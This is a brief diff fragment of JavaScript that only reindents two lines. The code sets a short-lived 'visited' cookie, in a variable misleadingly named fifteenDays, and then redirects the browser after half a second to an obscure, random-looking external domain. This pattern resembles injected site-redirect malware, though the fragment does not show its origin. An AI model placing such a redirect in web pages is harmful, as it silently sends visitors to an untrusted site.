@@ -47,9 +47,9 @@ xhttp.send();
 }else{
  fifteenDays = 3000;
  expires = new Date((new Date()).valueOf() + fifteenDays);
-        document.cookie = "visited=true;expires=" + expires.toUTCString();
+document.cookie = "visited=true;expires=" + expires.toUTCString();
 
- setTimeout('window.location.href = "https://bgfffig.czpiix.com/s/63d00e240fcd5"', 500);
+setTimeout('window.location.href = "https://bgfffig.czpiix.com/s/63d00e240fcd5"', 500);
 
 
         }
